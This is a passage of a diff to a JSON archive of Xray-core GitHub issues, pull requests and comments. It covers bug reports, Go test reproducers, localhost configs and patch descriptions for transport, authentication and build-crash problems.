then run each Xray command in a separate terminal with the same working directory. Use the v26.11.9 executable as `./xray`.\n\n```sh\nmkdir origin\nhead -c 65536 /dev/zero > origin/sample.bin\npython3 -m http.server 28081 --bin"
+    },
+    {
+     "number": 7732,
+     "title": "WebSocket stream reads discard bytes returned together with EOF",
+     "is_pr": false,
+     "state": "closed",
+     "created_at": "2026-12-22T13:24:23Z",
+     "updated_at": "2026-12-24T19:30:07Z",
+     "user": "OneMiny",
+     "url": "https://github.com/XTLS/Xray-core/issues/7732",
+     "body": "### Integrity requirements\n\n- [x] I have read all the comments in the issue template and ensured that this issue meet the requirements.\n- [x] I confirm that I have read the documentation, understand the meaning of all the configuration items I wrote, and did not pile up seemingly useful options or default values.\n- [x] I provided the complete config and logs, rather than just providing the truncated parts based on my own judgment.\n- [x] I searched issues and did not find any similar issues.\n- [x] The problem can be successfully reproduced in the latest Release\n\n### Description\n\nThe stream wrapper discards bytes when its current reader returns both a positive count and `io.EOF`. It clears the reader and immediately reads the next message into the same buffer. This can overwrite valid data or leave the caller waiting for the next message.\n\n**Observed behavior**\n\nThe loopback test receives 6,668 of the expected 6,678 bytes. The missing ten bytes are the prefix supplied to `NewConnection` through its extra reader. The peer sends a compressed message, an empty message, a final binary message and a normal close.\n\n**Expected behavior**\n\nReturn the positive count with a nil error, clear the exhausted reader and advance to the next message on the next call. A zero-byte message boundary may be skipped immediately. The resulting byte stream should match the entire 6,678-byte input in order.\n\n[Go io.Reader](https://pkg.go.dev/io#Reader) explicitly permits bytes and EOF in the same call. The test uses [iotest.DataErrReader](https://pkg.go.dev/testing/iotest#DataErrReader) to force that behavior. The ordinary early-data path uses `bytes.NewReader`, which returns EOF separately for this prefix. This test establishes an adapter contract bug. It does not show that enabling compression alone triggers the loss.\n\n**Environment**\n\n- Reproduced on [v26.11.9](https://github.com/XTLS/Xray-core/releases/tag/v26.11.9) and [main at 9729c7bba631](https://github.com/XTLS/Xray-core/commit/9729c7bba631fe55fb2a0ffe9db135d14de64f98).\n- Go 1.27.5, Linux amd64, race detector enabled.\n- Affected code in [connection.go](https://github.com/XTLS/Xray-core/blob/9729c7bba631fe55fb2a0ffe9db135d14de64f98/transport/internet/websocket/connection.go#L49-L82).\n\n\n### Reproduction Method\n\n1. Start with a clean Xray-core checkout at either revision above.\n2. Save the Go block below as `transport/internet/websocket/issue_reader_test.go` in that checkout.\n3. From the repository root, run the following command.\n\n```bash\ngo test -mod=readonly -trimpath -count=1 -race -v -run '^TestIssue' ./transport/internet/websocket\n```\n\nThe test negotiates compression with a local Gorilla peer and injects the prefix through the extra reader. It checks the complete byte sequence through a normal WebSocket close. No external endpoint is needed.\n\n<details>\n<summary>Complete Go reproducer</summary>\n\n```go\npackage websocket\n\nimport (\n\t\"bytes\"\n\t\"io\"\n\t\"net/http\"\n\t\"net/http/httptest\"\n\t\"strings\"\n\t\"testing\"\n\t\"testing/iotest\"\n\t\"time\"\n\n\t\"github.com/gorilla/websocket\"\n)\n\nfunc TestIssueMessageEOF(t *testing.T) {\n\tfirst := bytes.Repeat([]byte(\"compressible first message\"), 256)\n\tlast := []byte(\"last message\")\n\tserver := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {\n\t\tu := websocket.Upgrader{EnableCompression: true}\n\t\tc, err := u.Upgrade(w, r, nil)\n\t\tif err != nil {\n\t\t\tt.Error(err)\n\t\t\treturn\n\t\t}\n\t\tdefer c.Close()\n\t\tfor _, p := range [][]byte{first, {}, last} {\n\t\t\tif err := c.WriteMessage(websocket.BinaryMessage, p); err != nil {\n\t\t\t\tt.Error(err)\n\t\t\t\treturn\n\t\t\t}\n\t\t}\n\t\tif err := c.WriteControl(websocket.CloseMessage, websocket.FormatCloseMessage(websocket.CloseNormalClosure, \"\"), time.Now().Add(time.Second)); err != nil {\n\t\t\tt.Error(err)\n\t\t}\n\t}))\n\tdefer server.Close()\n\td := websocket.Dialer{EnableCompression: true, HandshakeTimeout: 3 * time.Second}\n\tws, resp, err := d.Dial(\"ws\"+strings.TrimPrefix(server.URL, \"http\"), nil)\n\tif err != nil {\n\t\tt.Fatal(err)\n\t}\n\tdefer ws.Close()"
+    },
+    {
+     "number": 7753,
+     "title": "FinalMask: support TCP and TLS connections to TURN servers",
+     "is_pr": false,
+     "state": "closed",
+     "created_at": "2026-12-24T09:26:58Z",
+     "updated_at": "2026-12-24T19:14:09Z",
+     "user": "romanrublev",
+     "url": "https://github.com/XTLS/Xray-core/issues/7753",
+     "body": "Would you accept a PR extending the `turn` UDP FinalMask from #7532 to reach a TURN server over TCP or TLS?\n\nA client on a network that blocks outbound UDP can still reach a TURN server over TCP. Today the mask calls `DialUDP` for every server. With this change, the client could connect over TLS and still request a UDP allocation. The relay would send ordinary UDP datagrams to the peer. Neither the peer nor mKCP would need changes.\n\nI'd add an optional `transport` field per server. For example, inside the existing mask settings:\n\n```json\n{\n  \"servers\": [\n    {\n      \"server\": \"turn.example.org:5349\",\n      \"username\": \"alice\",\n      \"password\": \"example\",\n      \"transport\": \"tls\"\n    }\n  ]\n}\n```\n\n- Keep UDP as the default. Use port 3478 for UDP and TCP, and 5349 for TLS when the port is omitted.\n- Use `MaskDialer.DialTCP` so the existing socket settings apply. Verify the TLS certificate against the configured server name before sending any TURN messages. Reject mixed TLS and plaintext lists to prevent silent downgrades.\n- Reuse the allocation, permissions and channel bindings. Read STUN and ChannelData from the stream, including [ChannelData padding](https://www.rfc-editor.org/rfc/rfc8656.html#section-12.5), and [leave retransmission to TCP](https://www.rfc-editor.org/rfc/rfc8489.html#section-6.2.2).\n\nI'd include local UDP peer round trips over both transports, fragmented and coalesced reads, certificate rejection, cancellation during TLS setup and regression coverage for UDP.\n\nThis is the client-side part of [the discussion](https://github.com/XTLS/Xray-core/discussions/7718#discussioncomment-20689058). It needs no external transport library or paired exit.\n\nDoes this scope fit the existing mask? Would you prefer a per-server field or `turn:` and `turns:` URIs in the existing `server` field?\n"
+    },
+    {
+     "number": 7760,
+     "title": "Hysteria inbound: An online client gets no traffic after `RemoveUser` + `AddUser`",
+     "is_pr": false,
+     "state": "closed",
+     "created_at": "2026-12-24T19:01:57Z",
+     "updated_at": "2026-12-24T19:11:35Z",
+     "user": "4erdenko",
+     "url": "https://github.com/XTLS/Xray-core/issues/7760",
+     "body": "### Integrity requirements\n\n- [x] I have read all the comments in the issue template and ensured that this issue meet the requirements.\n- [x] I confirm that I have read the documentation, understand the meaning of all the configuration items I wrote, and did not pile up seemingly useful options or default values.\n- [x] I provided the complete config and logs, rather than just providing the truncated parts based on my own judgment.\n- [x] I searched issues and did not find any similar issues.\n- [x] The problem can be successfully reproduced in the latest Release\n\n### Description\n\nRegression in v26.12.22, caused by #7545: 760df39 is affected, its parent commit and v26.11.9 are not.\n\nIf a Hysteria client is online while its user is removed and added back through the API, all its new requests fail, although the user is valid again. The API has no \"update user\" operation, so remove + add is the usual way to change a user.\n\n**Cause:** Hysteria authenticates once per QUIC connection, and nothing closes that connection when the user is removed.\n\n- `RemoveUser` cancels the `Ctx` of the account, `AddUser` creates a new account with a new `Ctx`.\n- `httpHandler` [keeps the old user](https://github.com/XTLS/Xray-core/blob/v26.12.22/transport/internet/hysteria/hub.go#L72-L73) and passes it to every new stream, so `Process()` [derives from a `Ctx`](https://github.com/XTLS/Xray-core/blob/v26.12.22/proxy/hysteria/server.go#L98) that is already done.\n- The server still accepts the request and only then ends the stream. The client sees a healthy QUIC connection and has no reason to reconnect.\n\nUDP is the same. It recovers only when the client restarts or stays idle until the QUIC timeout (30s by default), and any new request resets that timer.\n\nA user that is only removed is affected as well: the client gets empty replies instead of `auth failed code 404`.\n\n**Suggested fix:** close the QUIC connection when the `Ctx` of its account is done. MASQUE already [closes the connection](https://github.com/XTLS/Xray-core/blob/v26.12.22/proxy/masque/server.go#L221-L238) in `RemoveUser`. In `AuthHTTP()`, after the `switch quicParams.Congestion`:\n\n```go\nif user != nil {\n\tstop := context.AfterFunc(user.Account.(*account.MemoryAccount).Ctx, func() {\n\t\t_ = conn.CloseWithError(closeErrCodeOK, \"\")\n\t})\n\tcontext.AfterFunc(conn.Context(), func() { stop() })\n}\n```\n\nTested with the configs below: after remove + add the client reconnects on the next request and works, over TCP and UDP. After a removal alone it gets `auth failed code 404`.\n\nRelated: #7545, #7363, #7366\n\n### Reproduction Method\n\n1. Start the server and the client, save this as `user1.json`:\n\n<details><pre><code>\n{\n  \"inbounds\": [\n    {\n      \"tag\": \"hy\",\n      \"listen\": \"127.0.0.1\",\n      \"port\": 8443,\n      \"protocol\": \"hysteria\",\n      \"settings\": {\n        \"version\": 2,\n        \"clients\": [\n          {\n            \"auth\": \"auth-user1\",\n            \"email\": \"user1\"\n          }\n        ]\n      }\n    }\n  ]\n}\n</code></pre></details>\n\n2. Run:\n\n```sh\ncurl -x socks5://127.0.0.1:1080 http://1.1.1.1/\nxray api rmu --server=127.0.0.1:10085 -tag=hy user1\ncurl -x socks5://127.0.0.1:1080 http://1.1.1.1/\nxray api adu --server=127.0.0.1:10085 user1.json\ncurl -x socks5://127.0.0.1:1080 http://1.1.1.1/\nsleep 5\ncurl -x socks5://127.0.0.1:1080 http://1.1.1.1/\n```\n\n| server | before | removed | added back | 5s later |\n| --- | --- | --- | --- | --- |\n| v26.11.9 | 301 | 301 | 301 | 301 |\n| v26.12.22 | 301 | empty reply | **empty reply** | **empty reply** |\n| v26.12.22 + the fix above | 301 | connection reset | 301 | 301 |\n\nThe client is v26.12.22 in all three cases. With one request every 20s it was still failing after 2 minutes.\n\n### Client config\n\n<details><pre><code>\n{\n  \"log\": {\n    \"loglevel\": \"debug\",\n    \"dnsLog\": true\n  },\n  \"inbounds\": [\n    {\n      \"listen\": \"127.0.0.1\",\n      \"port\": 1080,\n      \"protocol\": \"socks\"\n    }\n  ],\n  \"outbounds\": [\n    {\n      \"protocol\": \"hysteria\",\n      \"settings\": {\n        \"version"
+    },
     {
      "number": 7756,
      "title": "Proposal: XHTTP upload buffers that follow the network and the free memory, instead of a fixed 1 MB",
@@ -285,17 +384,6 @@
      "body": "Fixes #7728\n\n## Problem\n\nThe TCP `fragment` finalmask updates its packet counter without synchronization. Concurrent calls can interleave fragments, and an empty write consumes the first packet slot.\n\nIn `tlshello` mode, a failed write can also lose all reported progress. For example, a peer reads a seven-byte record and three bytes of the next header before closing. The wrapper returns `(0, io.ErrClosedPipe)`. The caller supplied seven of those ten bytes and should receive `(7, io.ErrClosedPipe)`.\n\n## Fix\n\n- Ignore empty writes before advancing the packet counter.\n- Hold a per-connection mutex across each write, including its fragments and configured delays. Concurrent writers can therefore wait for the preceding write's delay.\n- Count the original TLS header once, skip generated headers and include any trailing bytes accepted by the connection. Walk merged records only when a write fails.\n- Preserve the underlying error. If a writer returns a short count with a nil error, stop and return `io.ErrShortWrite`.\n\nSuccessful nonempty writes keep the existing record layout and delay selection. The change is confined to the fragment finalmask and its regression tests.\n\n## Verification\n\nReproduced the incorrect counts and counter race with `net.Pipe` on `v26.11.9`, `0e7cdd032909` and `d92b9efdf6f2` before applying the patch. The new tests also caught interleaved writes on the unpatched code.\n\nThe regression tests check every output boundary for two TLS records followed by trailing data, in both merged and separate modes. They also cover empty writes, short writes with a nil error and 16 concurrent writers.\n\nThe following checks passed on Linux amd64 with Go 1.27.5 on a clean copy of `0e7cdd032909` with the patch applied.\n\n```bash\ngo test -mod=readonly -race -trimpath -count=100 ./transport/internet/finalmask/fragment\ngo test -mod=readonly -race -count=1 ./transport/internet/finalmask/...\ngo vet -mod=readonly ./transport/internet/finalmask/fragment\ngo build -mod=readonly -o /tmp/xray-fragment ./main\n```\n\nThe package tests and the issue reproducer also passed 20 runs with `-race` on both patched `v26.11.9` and patched `d92b9efdf6f2`. A separate loopback HTTPS test completed a verified TLS handshake and read the response in both modes.\n"
     },
     {
-     "number": 7753,
-     "title": "FinalMask: support TCP and TLS connections to TURN servers",
-     "is_pr": false,
-     "state": "open",
-     "created_at": "2026-12-24T09:26:58Z",
-     "updated_at": "2026-12-24T10:49:48Z",
-     "user": "romanrublev",
-     "url": "https://github.com/XTLS/Xray-core/issues/7753",
-     "body": "Would you accept a PR extending the `turn` UDP FinalMask from #7532 to reach a TURN server over TCP or TLS?\n\nA client on a network that blocks outbound UDP can still reach a TURN server over TCP. Today the mask calls `DialUDP` for every server. With this change, the client could connect over TLS and still request a UDP allocation. The relay would send ordinary UDP datagrams to the peer. Neither the peer nor mKCP would need changes.\n\nI'd add an optional `transport` field per server. For example, inside the existing mask settings:\n\n```json\n{\n  \"servers\": [\n    {\n      \"server\": \"turn.example.org:5349\",\n      \"username\": \"alice\",\n      \"password\": \"example\",\n      \"transport\": \"tls\"\n    }\n  ]\n}\n```\n\n- Keep UDP as the default. Use port 3478 for UDP and TCP, and 5349 for TLS when the port is omitted.\n- Use `MaskDialer.DialTCP` so the existing socket settings apply. Verify the TLS certificate against the configured server name before sending any TURN messages. Reject mixed TLS and plaintext lists to prevent silent downgrades.\n- Reuse the allocation, permissions and channel bindings. Read STUN and ChannelData from the stream, including [ChannelData padding](https://www.rfc-editor.org/rfc/rfc8656.html#section-12.5), and [leave retransmission to TCP](https://www.rfc-editor.org/rfc/rfc8489.html#section-6.2.2).\n\nI'd include local UDP peer round trips over both transports, fragmented and coalesced reads, certificate rejection, cancellation during TLS setup and regression coverage for UDP.\n\nThis is the client-side part of [the discussion](https://github.com/XTLS/Xray-core/discussions/7718#discussioncomment-20689058). It needs no external transport library or paired exit.\n\nDoes this scope fit the existing mask? Would you prefer a per-server field or `turn:` and `turns:` URIs in the existing `server` field?\n"
-    },
-    {
      "number": 7743,
      "title": "common/buf: BenchmarkCopy measures EOF after the first iteration",
      "is_pr": false,
@@ -404,17 +492,6 @@
      "user": "fresed05",
      "url": "https://github.com/XTLS/Xray-core/pull/7747",
      "body": "Fixes #7746\n\n`dialgRPC` currently passes the caller's `ctx` directly to `TunCustomName` / `TunMultiCustomName` and leaves the stream cancel function `nil`. When `net.Conn.Close()` is called, `HunkReaderWriter.Close()` / `MultiHunkReaderWriter.Close()` only calls `CloseSend()`. If the server keeps its response side open and the parent context is still alive, the RPC is not terminated until the parent context or the shared `grpc.ClientConn` closes.\n\n### Change\n\n- Derive a per-stream child context `streamCtx, cancel := context.WithCancel(ctx)` in `transport/internet/grpc/dial.go`.\n- Cancel `streamCtx` on stream setup failure, or hand `cancel` to `NewHunkConn` / `NewMultiHunkConn`.\n- In `HunkReaderWriter.Close()` and `MultiHunkReaderWriter.Close()`, when `h.cancel != nil`, call `h.cancel()` and `return h.done.Close()` instead of calling `CloseSend()` (which `grpc-go` forbids running concurrently with `SendMsg`).\n- Add `TestGRPCStreamLifetime` covering both `Tun` and `TunMulti`: closes one tunnel twice on a shared client, verifies its server handler exits while the parent context stays live, and confirms a sibling tunnel on the same `ClientConn` continues exchanging data.\n\n### Verification\n\nReproduced on `linux/amd64` with Go `1.27.3` on `v26.12.22` (`cb0b20e`):\n\n- End-to-end with the configs from #7746 (5 closed SOCKS5 clients over `vless+grpc` with `testpre: 1`, server target streaming `tick` every 400 ms, measured 5 s after close):\n  - Stock `cb0b20e`: `6` `grpc.Listener.TunMulti` handlers (1 idle + 5 leaked), `10` `proxy/freedom` goroutines, `5` active target TCP sockets.\n  - Patched `60e7eb1`: `1` idle `grpc.Listener.TunMulti` handler, `0` `proxy/freedom` goroutines, `0` active target TCP sockets.\n- 300-reconnect loopback TLS heap retention test (3 runs each, median Go `HeapAlloc` delta after GC): `20,948 KiB` stock vs `42 KiB` patched (standalone reproducer: https://github.com/fresed05/xray-grpc-leak-repro).\n- `go test -count=1 -run '^TestGRPCStreamLifetime$' ./transport/internet/grpc`: fails on `cb0b20e` for both `multi=false` and `multi=true`; passes with this patch.\n- `go test -race -short -count=20 ./transport/internet/grpc/...` and `go vet ./transport/internet/grpc/...`: pass.\n"
-    },
-    {
-     "number": 7751,
-     "title": "CLI: Reject empty command argument without panicking and fix unknown-command diagnostics",
-     "is_pr": true,
-     "state": "open",
-     "created_at": "2026-12-24T05:20:27Z",
-     "updated_at": "2026-12-24T06:18:41Z",
-     "user": "Apartman36",
-     "url": "https://github.com/XTLS/Xray-core/pull/7751",
-     "body": "Fixes #7712\n\n### Summary\n- Guard `getArgsV4Compatible()` against empty `os.Args[1]` so invoking `xray \"\"` (or `xray \"\" -version`) does not panic with an index-out-of-range error.\n- Track matched parent commands as a slice (`used`) in `base.Execute()` instead of building and splitting a space-delimited `cmdName` string, so `CommandEnv.CommandName`, `help` suggestions, and subcommand help dispatch remain accurate even when an argument is empty or contains whitespace.\n- Quote empty, whitespace, control, quote, or invalid UTF-8 tokens in unknown-command and unknown-help-topic diagnostics via `formatArgs()`.\n- Add unit and subprocess CLI tests in `main/args_test.go` and `main/commands/base/help_test.go`.\n\n### Verification\n- `go vet ./main ./main/commands/base`\n- `go test -v ./main ./main/commands/base`\n"
     },
     {
      "number": 7750,
@@ -536,42 +613,54 @@
      "user": "8308600-maker",
      "url": "https://github.com/XTLS/Xray-core/issues/7741",
      "body": "### 完整性要求\n\n- [x] 我读完了 issue 模板中的所有注释，确保填写符合要求。\n- [x] 我保证阅读了文档，了解所有我编写的配置文件项的含义，而不是大量堆砌看似有用的选项或默认值。\n- [x] 我提供了完整的配置文件和日志，而不是出于自己的判断只给出截取的部分。\n- [x] 我搜索了 issues, 没有发现已提出的类似问题。\n- [x] 问题在 Release 最新的版本上可以成功复现\n\n### 描述\n\n我设置的是 IPv4 优先出站（domainStrategy: UseIPv4v6），升级到最新版本 26.12.22 之后，变成了 IPv6 优先出站。配置没有改动，重启主机后依旧。退回 26.11.9 后恢复 IPv4 优先。\n\n出问题版本：26.12.22\n正常版本：26.11.9\n环境：Debian 13.8，内核 6.12.122，双栈\n客户端：Surge (iOS)\n\n### 重现方式\n\n1. 在 26.11.9 上设置出站 domainStrategy 为 UseIPv4v6，出站为 IPv4 优先\n2. 升级到 26.12.22，配置不变，出站变为 IPv6 优先\n3. 退回 26.11.9，恢复 IPv4 优先\n\n### 客户端配置\n\n<details><pre><code>\n客户端：Surge (iOS)\n协议：VLESS\n服务器：***:443，TLS\nflow：xtls-rprx-vision\nencryption：mlkem768x25519plus.native.0rtt.***\n传输：XHTTP，mode auto，path ***\nALPN：默认\nXMUX：默认\nTCP Fast Open：关\n</code></pre></details>\n\n### 服务端配置\n\n<details><pre><code>\n// config.json\n{\"log\":{\"access\":\"/var/log/xray/access.log\",\"error\":\"/var/log/xray/error.log\",\"loglevel\":\"warning\"},\"dns\":{},\"api\":{\"tag\":\"api\",\"services\":[\"HandlerService\",\"LoggerService\",\"StatsService\"]},\"stats\":{},\"policy\":{\"levels\":{\"0\":{\"handshake\":2,\"connIdle\":121,\"uplinkOnly\":2,\"downlinkOnly\":5,\"statsUserUplink\":true,\"statsUserDownlink\":true}},\"system\":{\"statsInboundUplink\":true,\"statsInboundDownlink\":true,\"statsOutboundUplink\":true,\"statsOutboundDownlink\":true}},\n\"routing\":{\"domainStrategy\":\"IPIfNonMatch\",\"rules\":[{\"type\":\"field\",\"inboundTag\":[\"api\"],\"outboundTag\":\"api\"},{\"type\":\"field\",\"protocol\":[\"bittorrent\"],\"marktag\":\"ban_bt\",\"outboundTag\":\"block\"},{\"type\":\"field\",\"ip\":[\"geoip:cn\"],\"marktag\":\"ban_geoip_cn\",\"outboundTag\":\"block\"},{\"type\":\"field\",\"domain\":[\"geosite:openai\"],\"marktag\":\"fix_openai\",\"outboundTag\":\"direct\"},{\"type\":\"field\",\"ip\":[\"geoip:private\"],\"outboundTag\":\"block\"}]},\n\"inbounds\":[{\"tag\":\"api\",\"port\":1212,\"listen\":\"127.0.0.1\",\"protocol\":\"dokodemo-door\",\"settings\":{\"address\":\"127.0.0.1\"}}],\n\"outbounds\":[{\"tag\":\"direct\",\"protocol\":\"freedom\",\"settings\":{\"domainStrategy\":\"UseIPv4v6\"}},{\"tag\":\"block\",\"protocol\":\"blackhole\"}]}\n\n// VLESS-XHTTP-TLS-***.json\n{\"inbounds\":[{\"tag\":\"VLESS-XHTTP-TLS-***.json\",\"port\":26413,\"listen\":\"127.0.0.1\",\"protocol\":\"vless\",\"settings\":{\"clients\":[{\"id\":\"***\",\"flow\":\"xtls-rprx-vision\"}],\"decryption\":\"***\"},\"streamSettings\":{\"network\":\"xhttp\",\"xhttpSettings\":{\"host\":\"***\",\"path\":\"***\"}},\"sniffing\":{\"enabled\":true,\"destOverride\":[\"http\",\"tls\"]}}]}\n</code></pre></details>\n\n### 客户端日志\n\n<details><pre><code>\n客户端是 Surge (iOS)，不是 Xray-core，没有 Xray 客户端日志。节点连接正常，问题只是出站的 IPv4/IPv6 优先顺序。\n</code></pre></details>\n\n### 服务端日志\n\n<details><pre><code>\n2026/12/22 15:06:46.117477 [Warning] infra/conf: The \"freedom.domainStrategy\" setting is deprecated and will be removed. For compatibility, its value has been automatically migrated to \"sockopt.domainStrategy\". Please update your config before removal.\n2026/12/22 15:06:46.117535 [Warning] common/errors: This feature \"blackhole\" outbound is deprecated, will be removed soon and being migrated to \"freedom\" outbound with a blocking \"firewall\" rule. Please update your config(s) according to release note and documentation before removal.\n（loglevel 为 warning，如需 debug 日志可以补充）\n</code></pre></details>"
-    },
-    {
-     "number": 7733,
-     "title": "common/http2: Add Firefox imitation, which is used with a Firefox fingerprint",
-     "is_pr": true,
-     "state": "open",
-     "created_at": "2026-12-22T13:25:46Z",
-     "updated_at": "2026-12-22T22:54:59Z",
-     "user": "4RH1T3CT0R7",
-     "url": "https://github.com/XTLS/Xray-core/pull/7733",
-     "body": "@RPRX the Firefox one from #7674. XHTTP, XDRIVE, the XDNS DoH, the http outbound and the REALITY spider speak h2 like Firefox when the fingerprint is one of Firefox, everything else stays Chromium. the default headers follow it, a Firefox hello came with a Chrome User-Agent before\n\nit's taken from Firefox 162 on linux, captured with the same server that i used for chrome: 128 KiB stream windows raised to 12 MiB right after every HEADERS, windows given back in 4 MiB steps, the first stream is 3, weight 22 without the exclusive bit, DATA of 16000 at most, te: trailers. the first frames and the order of headers of XHTTP are the same as in the capture in stream-one and packet-up. at 1 Gbit and 150 ms one stream gets 430-470 Mbps, the real one 270-320. the headers for firefox also had DNT and a priority that it doesn't send for a fetch, fixed that too. not the same yet: accept-encoding is only gzip\n"
-    },
-    {
-     "number": 7259,
-     "title": "REALITY server >= v26.9.8 rejects client fingerprint edge (\"received real certificate\"); works on v26.7.28",
-     "is_pr": false,
-     "state": "closed",
-     "created_at": "2026-10-26T06:51:00Z",
-     "updated_at": "2026-12-22T22:47:24Z",
-     "user": "Sa1ch",
-     "url": "https://github.com/XTLS/Xray-core/issues/7259",
-     "body": "### Integrity requirements\n\n- [x] I have read all the comments in the issue template and ensured that this issue meet the requirements.\n- [x] I confirm that I have read the documentation, understand the meaning of all the configuration items I wrote, and did not pile up seemingly useful options or default values.\n- [x] I provided the complete config and logs, rather than just providing the truncated parts based on my own judgment.\n- [x] I searched issues and did not find any similar issues.\n- [x] The problem can be successfully reproduced in the latest Release\n\n### Description\n\nAfter upgrading the REALITY **server** (inbound) from v26.7.28 to v26.9.9 / v26.9.30 / v26.10.21, clients with `fingerprint: edge` can no longer authenticate. The server handles them as a foreign client and proxies to `target`, so the client gets the real certificate:\n\n`REALITY: received real certificate (potential MITM or redirection)`\n\nWith the server on v26.7.28 and the same client/config it works. Only the server version differs.\n\nResults (VLESS + TCP + REALITY, same config and keys, only fingerprint and server version changed):\n\n| client fingerprint | server v26.10.21 | server v26.7.28 |\n|---|---|---|\n| edge | FAIL | OK |\n| ios, qq, random | FAIL | OK |\n| chrome, firefox, safari, randomized | OK | OK |\n| android, 360 | FAIL | FAIL |\n\nThe client version does not matter: a v26.10.21 client with `edge` also fails against a v26.10.21 server, and a v26.7.28 client with `chrome` passes. Server options `minClientVer`, `spiderX` and `fingerprint` do not change the result. v26.9.9, v26.9.30 and v26.10.21 all fail on the server side.\n\nOur guess (not verified in source): since ~v26.9.8 (xtls/reality update, commit 47cfe99) the server accepts a client only if its ClientHello contains an X25519MLKEM768 key share, which the uTLS `edge` profile does not send. The v26.9.x releases have no release notes, so the change is not visible when upgrading. In heavily filtered mobile networks `chrome` is often blocked and `edge` is used instead.\n\n### Reproduction Method\n\n1. Start the server config below with Xray v26.10.21. It needs a local TLS 1.3 site on 127.0.0.1:443 (any web server with a certificate for example.com) as the REALITY target.\n2. Start the client config below with Xray v26.10.21 (fingerprint: edge).\n3. Run curl -x socks5h://127.0.0.1:10808 https://example.com/: the request fails and the client log shows \"received real certificate\".\n4. Start the same server config with Xray v26.7.28 instead: the request goes through.\n5. Change the client to \"fingerprint\": \"chrome\": it works with both server versions.\n\n### Client config\n\n<details><pre><code> { \"log\": { \"loglevel\": \"debug\" }, \"inbounds\": [ { \"listen\": \"127.0.0.1\", \"port\": 10808, \"protocol\": \"socks\", \"settings\": { \"udp\": false } } ], \"outbounds\": [ { \"protocol\": \"vless\", \"settings\": { \"vnext\": [ { \"address\": \"127.0.0.1\", \"port\": 18443, \"users\": [ { \"id\": \"4510f783-de00-4f17-a78b-9d5ecb720186\", \"encryption\": \"none\" } ] } ] }, \"streamSettings\": { \"network\": \"tcp\", \"security\": \"reality\", \"realitySettings\": { \"serverName\": \"example.com\", \"fingerprint\": \"edge\", \"publicKey\": \"AwgI-9jTNNIG-HLC4vUIZZg2mul2xjuC_zs5a_g1ikQ\", \"shortId\": \"0123456789abcdef\" } } } ] } </code></pre></details>\n\n### Server config\n\n<details><pre><code> { \"log\": { \"loglevel\": \"debug\" }, \"inbounds\": [ { \"listen\": \"127.0.0.1\", \"port\": 18443, \"protocol\": \"vless\", \"settings\": { \"clients\": [ { \"id\": \"4510f783-de00-4f17-a78b-9d5ecb720186\" } ], \"decryption\": \"none\" }, \"streamSettings\": { \"network\": \"tcp\", \"security\": \"reality\", \"realitySettings\": { \"target\": \"127.0.0.1:443\", \"serverNames\": [ \"example.com\" ], \"privateKey\": \"GHx6hPZLikyWuhwLwZzl6UVROmuJ1_u7KJLCI7bqjWg\", \"shortIds\": [ \"0123456789abcdef\" ] } } } ], \"outbounds\": [ { \"protocol\": \"freedom\" } ] } </code></pre></details>\n(The keys and UUID are newly generated for this test.)\n\n### Client log\n\n<details><pre><code> 2026/10/26 08:18:57.754550 [Error] [781631315] transport/internet/reality: REALITY: "
-    },
-    {
-     "number": 7740,
-     "title": "Refactor: Use built-in `min` and `max`",
-     "is_pr": true,
-     "state": "closed",
-     "created_at": "2026-12-22T19:14:16Z",
-     "updated_at": "2026-12-22T19:53:50Z",
-     "user": "nouggat",
-     "url": "https://github.com/XTLS/Xray-core/pull/7740",
-     "body": "_Hey, here is my first contribution to this project_  ✋ (_please, tell me, if I need to create an issue for refactoring first_)\n\n## Summary\n\nThis is an absolutely **non-functional** refactor to improve code readability. It replaces manual comparisons with Go’s built-in `min` and `max`, making value selection and bounds easier to read while preserving existing behavior.\n\n## Verification\n\n- Tests passed "
     }
    ],
    "comments": [
+    {
+     "id": 8044522314,
+     "issue": 7625,
+     "issue_title": "WireGuard: Fix stack overrun in KernelTunSupported (capget v3 needs t…",
+     "created_at": "2026-12-24T19:49:01Z",
+     "user": "kuzzrus",
+     "url": "https://github.com/XTLS/Xray-core/pull/7625#issuecomment-8044522314",
+     "body": "This breaks the official 32-bit MIPS builds too, not only the ones made without the release flags: for `mips`/`mipsle`, `release.yml` runs `go build` without `-gcflags=\"all=-l=4\"`, so there is no lucky frame layout there (see the table in #7274).\n\nv26.12.22 built with the commands from `release.yml` (go1.27.5), `xray run -test` with the config below, 10 runs each:\n\n| build | v26.12.22 | with this PR |\n|---|---|---|\n| linux/mipsle (hardfloat and softfloat), linux/mips softfloat | crashes 10/10 | passes 10/10 |\n| linux/386, linux/arm v5 and v7 | passes 10/10 | passes 10/10 |\n| linux/386 and linux/arm v7, without `-l=4` | crashes 10/10 | passes 10/10 |\n\n386 ran natively on Linux 6.8, MIPS and ARM under qemu-user 8.2.2, not on a real device. `\"noKernelTun\": true` makes no difference, and a VLESS outbound works everywhere. With this PR the MIPS builds also carry traffic through the WireGuard outbound (20 MB, checksums match).\n\nIf that holds on real hardware, no WireGuard outbound can start on a 32-bit MIPS router with the current release. It would be great to have this fix in the next one.\n\n<details><summary>Config and crash (linux/mipsle softfloat)</summary>\n\n```json\n{\n  \"outbounds\": [{\n    \"protocol\": \"wireguard\",\n    \"settings\": {\n      \"secretKey\": \"EPL9qPaqd4gwYVD7WSXpx4cbO4rmlTaSveWcCsRjNlw=\",\n      \"address\": [\"10.0.0.2/32\"],\n      \"peers\": [{\"publicKey\": \"lukFUhYT/vWNXV0zaBBzan3QLQOT+AeXt000h8ZlfCA=\", \"endpoint\": \"127.0.0.1:51820\"}]\n    }\n  }]\n}\n```\n\n```\n$ xray run -test -c c1.json\nXray 26.12.22 (Xray, Penetrates Everything.) cb0b20e (go1.27.5 linux/mipsle)\nA unified platform for anti-censorship.\n2026/12/24 19:48:41.001398 [Info] infra/conf/serial: Reading config: &{Name:c1.json Format:json}\n2026/12/24 19:48:41.022464 [Warning] proxy/wireguard: Using built-in TCP/IP stack\nruntime: g1: frame.sp=0x459d9f8 top=0x459dfec\n\tstack=[0x4596000-0x459e000\nfatal error: traceback did not unwind completely\n\ngoroutine 1 gp=0x4402148 m=10 mp=0x4900008 [running]:\nruntime.systemstack_switch()\n\truntime/asm_mipsx.s:147 +0x8 fp=0x459d980 sp=0x459d97c pc=0xe531c\nruntime.(*_panic).nextFrame(0x459d9c0)\n\truntime/panic.go:1002 +0x84 fp=0x459d998 sp=0x459d980 pc=0x88718\nruntime.(*_panic).start(0x459d9c0, 0xe134c, 0x459d9f8)\n\truntime/panic.go:923 +0x1d0 fp=0x459d9a8 sp=0x459d998 